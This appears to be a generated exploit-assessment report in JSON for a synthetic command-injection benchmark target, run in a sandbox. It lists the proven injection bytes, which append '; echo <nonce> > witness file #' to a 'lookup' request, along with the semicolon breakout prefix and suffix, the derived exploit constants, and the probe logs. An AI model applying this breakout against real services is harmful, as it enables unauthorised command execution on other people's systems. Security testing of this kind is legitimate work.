@@ -1,0 +1,496 @@
+{
+  "title": "s-command-injection \u2014 Exploitable (exec-class assessment)",
+  "kind": "exploit-v2-run",
+  "snapshot_id": "0e9e687fb43fdfa5",
+  "metadata": {
+    "spec_name": "s-command-injection",
+    "spec_digest": "aa5782333f1df43f",
+    "effect": "exec",
+    "milestone": 6,
+    "claim_tier": "exploitable",
+    "final_status": "exploitable",
+    "verification_grade": "ablation",
+    "mode": "mechanical",
+    "cvss_vector": ""
+  },
+  "summary": {
+    "claim": "Exploitable \u2014 proven == true at milestone M6 with verification grade 'ablation' \u2014 the ablation differential banked every arm",
+    "proven": true,
+    "executions": 459,
+    "duration_s": 9.4
+  },
+  "blocks": [
+    {
+      "kind": "section",
+      "title": "Advisory",
+      "children": [
+        {
+          "kind": "section",
+          "title": "Assessment",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "Claim: Exploitable (milestone M6). proven == true at milestone M6 with verification grade 'ablation' \u2014 the ablation differential banked every arm. The engine's milestone scale assigns M0, M1, M2 and M6; intermediate rungs are reserved and never assigned.",
+              "source_refs": [
+                "report.json:proven",
+                "report.json:milestone",
+                "report.json:verification_grade",
+                "report.json:verdict_arms"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Engagement and provenance",
+          "children": [
+            {
+              "kind": "table",
+              "columns": [
+                "fact",
+                "value"
+              ],
+              "rows": [
+                [
+                  "target",
+                  "s-command-injection"
+                ],
+                [
+                  "spec digest",
+                  "aa5782333f1df43f"
+                ],
+                [
+                  "engagement",
+                  "corpus"
+                ],
+                [
+                  "scope",
+                  "replica-only"
+                ],
+                [
+                  "authorization provenance",
+                  "legacy-string"
+                ],
+                [
+                  "run mode",
+                  "mechanical"
+                ],
+                [
+                  "confinement",
+                  "landlock abi 8 (core.sandbox)"
+                ],
+                [
+                  "executions",
+                  459
+                ],
+                [
+                  "duration (s)",
+                  9.4
+                ]
+              ],
+              "source_refs": [
+                "report.json:spec_name",
+                "report.json:spec_digest",
+                "report.json:manifest",
+                "report.json:confinement",
+                "report.json:executions",
+                "report.json:duration_s"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "What was demonstrated",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "Verification grade: ablation. Every differential arm below is quoted from the oracle's own evidence; the compiled exploit replays the proven attack with fresh witnesses.",
+              "source_refs": [
+                "report.json:verification_grade",
+                "report.json:verdict_arms"
+              ]
+            },
+            {
+              "kind": "list",
+              "items": [
+                "ablated: False nonce never reached the witness",
+                "attack_0: True witness file carries nonce xpn53f9eb66f567ba81 | exec:/bin/sh [sh, -c, --, getent hosts x; echo xpn53f9eb66f567ba81 > /tmp/xp-w0t9pof6/witness/wbe402ac5 #]",
+                "attack_1: True witness file carries nonce xpn57f7c09915bd4649 | exec:/bin/sh [sh, -c, --, getent hosts x; echo xpn57f7c09915bd4649 > /tmp/xp-w0t9pof6/witness/wf19af075 #]",
+                "benign: False nonce never reached the witness"
+              ],
+              "source_refs": [
+                "report.json:verdict_arms.ablated",
+                "report.json:verdict_arms.attack_0",
+                "report.json:verdict_arms.attack_1",
+                "report.json:verdict_arms.benign"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Severity (CVSS 3.1)",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "No CVSS vector: synthetic/benchmark row (manifest id 'corpus', provenance 'legacy-string') \u2014 CVSS is scored only for engagement-manifested targets",
+              "source_refs": [
+                "report.json:manifest"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Reliability",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "Reliability: NOT MEASURED \u2014 no hardening pass has run; no reliability is implied.",
+              "source_refs": [
+                "report.json:spec_digest"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Coverage",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "No coverage certificate was recorded.",
+              "source_refs": [
+                "report.json:milestone"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Recommended next steps",
+          "children": [
+            {
+              "kind": "list",
+              "items": [
+                "none recorded"
+              ],
+              "source_refs": [
+                "report.json:milestone"
+              ]
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "kind": "section",
+      "title": "Technical deep dive",
+      "children": [
+        {
+          "kind": "section",
+          "title": "Run identity",
+          "children": [
+            {
+              "kind": "table",
+              "columns": [
+                "fact",
+                "value"
+              ],
+              "rows": [
+                [
+                  "target",
+                  "s-command-injection"
+                ],
+                [
+                  "spec digest",
+                  "aa5782333f1df43f"
+                ],
+                [
+                  "engagement",
+                  "corpus"
+                ],
+                [
+                  "scope",
+                  "replica-only"
+                ],
+                [
+                  "authorization provenance",
+                  "legacy-string"
+                ],
+                [
+                  "run mode",
+                  "mechanical"
+                ],
+                [
+                  "confinement",
+                  "landlock abi 8 (core.sandbox)"
+                ],
+                [
+                  "executions",
+                  459
+                ],
+                [
+                  "duration (s)",
+                  9.4
+                ]
+              ],
+              "source_refs": [
+                "report.json:spec_name",
+                "report.json:spec_digest",
+                "report.json:manifest",
+                "report.json:confinement",
+                "report.json:executions",
+                "report.json:duration_s"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Milestone and claim",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "Exploitable \u2014 proven == true at milestone M6 with verification grade 'ablation' \u2014 the ablation differential banked every arm. The engine's milestone scale assigns M0, M1, M2 and M6; intermediate rungs are reserved and never assigned.",
+              "source_refs": [
+                "report.json:proven",
+                "report.json:milestone",
+                "report.json:verification_grade",
+                "report.json:verdict_arms"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Levers (derived, correlated)",
+          "children": [
+            {
+              "kind": "list",
+              "items": [
+                "shell_context@tcp/frame:6c6f6f6b757020:0a :: exec:/bin/sh [sh, -c, --, getent hosts xpc45ed84c9]",
+                "exec_arg@tcp/frame:6c6f6f6b757020:0a :: exec:/usr/bin/getent [getent, hosts, xpc45ed84c9]",
+                "query_context@tcp/frame:6c6f6f6b757020:0a :: quote-sensitive ('): broken=exit=0,sig=None,out=0e1a28d6 vs plain=exit=0,sig=None,out=0df5fcdf"
+              ],
+              "source_refs": [
+                "report.json:levers[0]",
+                "report.json:levers[1]",
+                "report.json:levers[2]"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Plans",
+          "children": [
+            {
+              "kind": "list",
+              "items": [
+                "shell-breakout: requires shell_context \\u2192 exec",
+                "argv-injection: requires exec_arg \\u2192 exec",
+                "serializer-roundtrip-exec: requires  \\u2192 exec",
+                "url-transport-exec: requires exec_arg \\u2192 exec",
+                "sql-union-read: requires query_context \\u2192 arb_read",
+                "gated-disclosure-read: requires  \\u2192 arb_read",
+                "frame-link-poison: requires  \\u2192 arb_read"
+              ],
+              "source_refs": [
+                "report.json:plans[0]",
+                "report.json:plans[1]",
+                "report.json:plans[2]",
+                "report.json:plans[3]",
+                "report.json:plans[4]",
+                "report.json:plans[5]",
+                "report.json:plans[6]"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Differential verdict",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "Verification grade: ablation.",
+              "source_refs": [
+                "report.json:verification_grade"
+              ]
+            },
+            {
+              "kind": "table",
+              "columns": [
+                "arm",
+                "evidence"
+              ],
+              "rows": [
+                [
+                  "ablated",
+                  "False nonce never reached the witness"
+                ],
+                [
+                  "attack_0",
+                  "True witness file carries nonce xpn53f9eb66f567ba81 \\| exec:/bin/sh [sh, -c, --, getent hosts x; echo xpn53f9eb66f567ba81 > /tmp/xp-w0t9pof6/witness/wbe402ac5 #]"
+                ],
+                [
+                  "attack_1",
+                  "True witness file carries nonce xpn57f7c09915bd4649 \\| exec:/bin/sh [sh, -c, --, getent hosts x; echo xpn57f7c09915bd4649 > /tmp/xp-w0t9pof6/witness/wf19af075 #]"
+                ],
+                [
+                  "benign",
+                  "False nonce never reached the witness"
+                ]
+              ],
+              "source_refs": [
+                "report.json:verdict_arms.ablated",
+                "report.json:verdict_arms.attack_0",
+                "report.json:verdict_arms.attack_1",
+                "report.json:verdict_arms.benign"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Artifact provenance",
+          "children": [
+            {
+              "kind": "list",
+              "title": "Attack-byte witnesses",
+              "items": [
+                "attack[0] = b'lookup x; echo xpn53f9eb66f567ba81 > /tmp/xp-w0t9pof6/witness/wbe402ac5 #\\\\n'",
+                "attack[1] = b'lookup x; echo xpn57f7c09915bd4649 > /tmp/xp-w0t9pof6/witness/wf19af075 #\\\\n'"
+              ],
+              "source_refs": [
+                "exploit.py:attack[0]",
+                "exploit.py:attack[1]"
+              ]
+            },
+            {
+              "kind": "table",
+              "title": "Derived constants",
+              "columns": [
+                "constant",
+                "value",
+                "derivation"
+              ],
+              "rows": [
+                [
+                  "delivery channel",
+                  "'tcp'",
+                  "lever discovery: correlated canary delta on this channel"
+                ],
+                [
+                  "channel encoding",
+                  "'frame:6c6f6f6b757020:0a'",
+                  "trace-diff canary + correlation; verb 'lookup ' from binary strings, line-framed"
+                ],
+                [
+                  "breakout prefix",
+                  "'x; '",
+                  "breakout 'semicolon' \\u2014 differential-proven (False nonce never reached the witness)"
+                ],
+                [
+                  "breakout suffix",
+                  "' #'",
+                  "breakout 'semicolon' suffix"
+                ],
+                [
+                  "wire builder",
+                  "",
+                  "prefix + payload + suffix over the proven breakout"
+                ],
+                [
+                  "default payload",
+                  "''",
+                  "operator-supplied at run time"
+                ]
+              ],
+              "source_refs": [
+                "exploit.py:const.delivery channel",
+                "exploit.py:const.channel encoding",
+                "exploit.py:const.breakout prefix",
+                "exploit.py:const.breakout suffix",
+                "exploit.py:const.wire builder",
+                "exploit.py:const.default payload"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Coverage certificate",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "No coverage certificate was recorded.",
+              "source_refs": [
+                "report.json:milestone"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Severity (CVSS 3.1)",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "No CVSS vector: synthetic/benchmark row (manifest id 'corpus', provenance 'legacy-string') \u2014 CVSS is scored only for engagement-manifested targets",
+              "source_refs": [
+                "report.json:manifest"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Reliability",
+          "children": [
+            {
+              "kind": "paragraph",
+              "text": "Reliability: NOT MEASURED \u2014 no hardening pass has run; no reliability is implied.",
+              "source_refs": [
+                "report.json:spec_digest"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Search log (bounded)",
+          "children": [
+            {
+              "kind": "code",
+              "text": "[shell-breakout] channel transform: frame:6c6f6f6b757020:0a (trace-diff canary + correlation; verb 'lookup ' from binary strings, line-framed)\n[shell-breakout] candidate semicolon: quick=pass\n[shell-breakout] candidate semicolon: differential PROVEN",
+              "source_refs": [
+                "report.json:search_log"
+              ]
+            }
+          ]
+        },
+        {
+          "kind": "section",
+          "title": "Probe log (bounded)",
+          "children": [
+            {
+              "kind": "code",
+              "text": "tcp: baseline exit=0 dur=0.06s out=2B err=0B trace=bind=1,exec=1,open_read=2 | A exit=0 dur=0.01s out=2B err=0B trace=bind=1,exec=1,open_read=2 | B exit=0 dur=0.01s out=2B err=0B trace=bind=1,exec=1,open_read=2\n  vocab verb 'lookup ': lever shell_context\n  vocab verb 'lookup ': lever exec_arg\n  grammar probe sql-quote-pair via frame:6c6f6f6b757020:0a: lever query_context\n  session screen: tcp holds a second round open after the reply (via frame:6c6f6f6b757020:0a) \\u2014 interaction=session",
+              "source_refs": [
+                "report.json:probe_log"
+              ]
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "diagnostics": [
+    "cvss: synthetic/benchmark row (manifest id 'corpus', provenance 'legacy-string') \u2014 CVSS is scored only for engagement-manifested targets"
+  ],
+  "schema_version": 1,
+  "builder_version": "exploit-v2-report/1"
+}
